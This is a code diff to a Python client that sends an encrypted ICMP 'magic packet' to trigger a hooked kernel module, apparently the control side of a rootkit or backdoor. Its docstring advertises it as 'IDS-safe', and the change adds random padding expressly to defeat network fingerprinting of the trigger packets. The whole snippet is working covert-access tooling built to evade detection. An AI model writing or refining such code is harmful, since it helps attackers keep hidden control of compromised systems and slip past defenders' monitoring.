@@ -6,7 +6,7 @@ No plaintext signature — IDS-safe. Timestamp window ±30s (anti-replay).
 
 Secret comes from config.mk TRIGGER_SECRET (must match module build).
 """
-import socket, struct, sys, time, os
+import socket, struct, sys, time, os, random
 
 # magic must match the module build (config.mk ICMP_MAGIC_PAYLOAD is the
 # single source; override here only for ad-hoc tests)
@@ -63,7 +63,12 @@ def make_payload():
     ts = int(time.time()) & 0xffffffff
     pt = MAGIC + struct.pack(">I", ts)
     ct = chacha20_xor(pt, TRIGGER_SECRET, nonce)
-    return nonce + ct
+    encrypted = nonce + ct
+    # Random padding (16-48 bytes) to vary packet size and defeat
+    # fingerprinting on fixed 24-byte ICMP payloads.
+    # Kernel hook_icmp_rcv only reads the first 24 bytes (payload_len >= 24).
+    padding = os.urandom(random.randint(16, 48))
+    return encrypted + padding
 
 
 def calculate_checksum(data):
